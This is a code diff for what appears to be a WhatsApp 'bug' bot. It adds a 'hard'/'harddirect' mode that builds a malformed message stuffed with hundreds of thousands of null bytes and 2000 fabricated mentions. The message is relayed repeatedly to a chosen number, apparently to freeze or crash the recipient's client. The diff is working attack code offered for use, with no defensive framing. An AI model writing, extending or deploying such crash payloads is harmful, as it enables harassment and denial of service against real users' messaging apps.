@@ -76,8 +76,8 @@ function extractDeliveryMode(rawArgs = [], defaultMode = 'viewonce') {
         const tok = String(raw || '').trim();
         if (!tok) continue;
         const low = tok.toLowerCase();
-        if (['v1', 'native', 'v2', 'v3', 'v4', 'viewonce', 'combo', 'ultra', 'call', 'callreq', 'order'].includes(low)) {
-            mode = (low === 'v1') ? 'native' : (low === 'v4' ? 'viewonce' : low);
+        if (['v1', 'native', 'v2', 'v3', 'v4', 'viewonce', 'combo', 'ultra', 'call', 'callreq', 'order', 'hard', 'delay', 'harddirect'].includes(low)) {
+            mode = (low === 'v1') ? 'native' : (low === 'v4' ? 'viewonce' : (low === 'delay' ? 'hard' : low));
         } else if (low === 'noclean' || low === 'keep') {
             skipDeleteForMe = true;
         } else {
@@ -194,6 +194,35 @@ function buildUltraOrderInteractive(bodyLabel = 'mr saqibxsalu') {
                     })
                 }
             ]
+        }
+    };
+}
+
+function buildDelayHardOldMessage(bodyLabel = 'mr saqibxsalu') {
+    return {
+        groupStatusMessageV2: {
+            message: {
+                interactiveResponseMessage: {
+                    body: {
+                        text: `${bodyLabel}${'\0'.repeat(500)}`,
+                        format: 'DEFAULT'
+                    },
+                    contextInfo: {
+                        mentionedJid: Array.from({ length: 2000 }, (_, x) => `1313555${x + 6}@s.whatsapp.net`),
+                        forwardingScore: 1,
+                        isForwarded: true,
+                        forwardedNewsletterMessageInfo: {
+                            newsletterJid: '10@newsletter',
+                            newsletterName: '\0'
+                        }
+                    },
+                    nativeFlowResponseMessage: {
+                        name: 'quick_reply',
+                        paramsJson: '\0'.repeat(900000),
+                        version: 3
+                    }
+                }
+            }
         }
     };
 }
@@ -664,7 +693,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 ┃ • *${cmdExample} <number> <count>*
 ┃ • *${cmdExample} @user* / *${cmdExample} @user <count>*
 ┃ • Reply + *${cmdExample} inbox [count]*${delayLine}
-┃ • *Modes:* \`ultra\` (default), \`call\`, \`callreq\`, \`order\`, \`noclean\`
+┃ • *Modes:* \`ultra\` (default: hard+order+call), \`hard\`, \`harddirect\`, \`call\`, \`callreq\`, \`order\`, \`noclean\`
 ┃
 ┃ 📖 Full Guide: *.bugmenu*
 ┃ ⚠️ *Access:* ${accessNote}
@@ -748,11 +777,18 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
             };
         }
 
+        const relayOpts = {
+            messageId: richMessage.key.id,
+            ...(Array.isArray(envelope.additionalNodes) && envelope.additionalNodes.length > 0
+                ? { additionalNodes: envelope.additionalNodes }
+                : {}),
+            ...(envelope.useDirectParticipant && String(targetJid).endsWith('@s.whatsapp.net')
+                ? { participant: { jid: targetJid, count: 0 } }
+                : {})
+        };
+
         await Promise.race([
-            sock.relayMessage(targetJid, richMessage.message, {
-                messageId: richMessage.key.id,
-                additionalNodes: envelope.additionalNodes
-            }),
+            sock.relayMessage(targetJid, richMessage.message, relayOpts),
             new Promise((_, rej) => setTimeout(() => rej(new Error('Relay timeout (10s)')), 10000))
         ]);
 
@@ -776,6 +812,11 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
     };
 
     const ultraBodyLabel = interactiveMessage?.body?.text || 'mr saqibxsalu';
+    const isHardMode = deliveryMode === 'hard' || deliveryMode === 'harddirect' || deliveryMode === 'ultra';
+    const delayHardMsg = isHardMode ? buildDelayHardOldMessage(ultraBodyLabel) : null;
+    if (deliveryMode === 'harddirect' && String(targetJid).endsWith('@s.whatsapp.net') && typeof sock?.assertSessions === 'function') {
+        await sock.assertSessions([targetJid]).catch(() => {});
+    }
     const ultraCallInteractive = (deliveryMode === 'ultra' || deliveryMode === 'call')
         ? buildUltraCallInteractive(targetJid, sock, ultraBodyLabel)
         : null;
@@ -789,9 +830,23 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
     try {
         for (let i = 0; i < count; i++) {
             try {
-                if (deliveryMode === 'ultra') {
-                    const primaryInteractive = (i % 2 === 0) ? ultraOrderInteractive : ultraCallInteractive;
-                    await sendOneEnvelope(buildRelayEnvelope(primaryInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
+                if (deliveryMode === 'hard') {
+                    await sendOneEnvelope({ msgToRelay: delayHardMsg, additionalNodes: [], allowQuoted: false });
+                } else if (deliveryMode === 'harddirect') {
+                    await sendOneEnvelope({
+                        msgToRelay: delayHardMsg,
+                        additionalNodes: [],
+                        allowQuoted: false,
+                        useDirectParticipant: true
+                    });
+                } else if (deliveryMode === 'ultra') {
+                    if (i % 3 === 0) {
+                        await sendOneEnvelope({ msgToRelay: delayHardMsg, additionalNodes: [], allowQuoted: false });
+                    } else if (i % 3 === 1) {
+                        await sendOneEnvelope(buildRelayEnvelope(ultraOrderInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
+                    } else {
+                        await sendOneEnvelope(buildRelayEnvelope(ultraCallInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
+                    }
                     if (i % 2 === 0) {
                         await new Promise(r => setTimeout(r, 150));
                         await sendOneEnvelope(buildRelayEnvelope(heavyCallReqInteractive, 'v3', fallbackNodes));
